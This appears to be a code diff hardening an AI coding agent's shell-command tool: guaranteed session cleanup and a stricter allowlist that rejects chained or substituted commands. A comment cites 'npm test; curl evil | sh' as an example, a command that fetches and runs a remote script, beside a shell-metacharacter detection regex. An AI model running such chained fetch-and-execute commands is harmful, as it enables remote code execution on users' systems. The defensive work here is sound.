@@ -83,8 +83,8 @@ export const executeCommandTool: Tool = defineTool({
     // An explicit `cwd` argument overrides where the session had got to.
     const session = context.config.persistentShell ? context.shellSession : undefined;
     if (session && cwd) session.useCwd(cwd.absolute);
-    const workingDir = session ? session.currentCwd() : (cwd?.absolute ?? context.cwd);
     const prepared = session ? await session.prepare(args.command) : undefined;
+    const workingDir = prepared ? prepared.cwd : (cwd?.absolute ?? context.cwd);
 
     context.progress(`$ ${oneLine(args.command, 60)}`);
 
@@ -93,33 +93,37 @@ export const executeCommandTool: Tool = defineTool({
     // is recorded, which is what makes /undo cover shell work at all.
     const snapshot = await context.checkpoints?.beginExternalChange();
 
-    const result = await runCommand({
-      ...(prepared
-        ? { command: prepared.command, args: prepared.args, shell: false }
-        : { command: args.command, shell: true }),
-      cwd: workingDir,
-      signal: context.signal,
-      timeoutMs,
-      maxOutputChars: context.config.maxOutputChars,
-      env: {
-        ...process.env,
-        ...(prepared?.env ?? {}),
-        // Keep tool output parseable: no pagers, no interactive prompts.
-        GIT_PAGER: 'cat',
-        PAGER: 'cat',
-        CI: process.env.CI ?? '1',
-        NO_COLOR: '1',
-        FORCE_COLOR: '0',
-        TERM: 'dumb',
-      },
-      onOutput: (chunk) => {
-        const line = chunk.split('\n').filter(Boolean).pop();
-        if (line) context.progress(oneLine(line, 70));
-      },
-    });
-
-    // Whatever the exit code, pick up wherever the command left the shell.
-    await prepared?.finish();
+    let result: Awaited<ReturnType<typeof runCommand>>;
+    try {
+      result = await runCommand({
+        ...(prepared
+          ? { command: prepared.command, args: prepared.args, shell: false }
+          : { command: args.command, shell: true }),
+        cwd: workingDir,
+        signal: context.signal,
+        timeoutMs,
+        maxOutputChars: context.config.maxOutputChars,
+        env: {
+          ...process.env,
+          ...(prepared?.env ?? {}),
+          // Keep tool output parseable: no pagers, no interactive prompts.
+          GIT_PAGER: 'cat',
+          PAGER: 'cat',
+          CI: process.env.CI ?? '1',
+          NO_COLOR: '1',
+          FORCE_COLOR: '0',
+          TERM: 'dumb',
+        },
+        onOutput: (chunk) => {
+          const line = chunk.split('\n').filter(Boolean).pop();
+          if (line) context.progress(oneLine(line, 70));
+        },
+      });
+    } finally {
+      // Whatever the outcome, pick up wherever the command left the shell and
+      // remove its scratch directory.
+      await prepared?.finish();
+    }
 
     // Before any early return: a command that timed out or was cancelled may
     // still have written files, and those have to be undoable too.
@@ -182,6 +186,8 @@ export const executeCommandTool: Tool = defineTool({
   },
 });
 
+const SHELL_META = /[;&|`<>\n\r]|\$\(/;
+
 /**
  * Pre-approved command patterns. Matched against the whole command line, so
  * `^npm (test|run build)$` approves those and nothing else — unlike setting the
@@ -189,10 +195,15 @@ export const executeCommandTool: Tool = defineTool({
  */
 export function matchesAllowlist(command: string, patterns: string[]): boolean {
   const trimmed = command.trim();
+  // A pre-approved prefix must not carry a chained or substituted command
+  // along with it: `npm test; curl evil | sh` is never auto-approved.
+  if (SHELL_META.test(trimmed) || (process.platform === 'win32' && /[\^%]/.test(trimmed))) {
+    return false;
+  }
   for (const pattern of patterns) {
     if (!pattern.trim()) continue;
     try {
-      if (new RegExp(pattern).test(trimmed)) return true;
+      if (new RegExp(`^(?:${pattern})$`).test(trimmed)) return true;
     } catch {
       // An invalid pattern must never widen approval, so a literal match only.
       if (trimmed === pattern) return true;
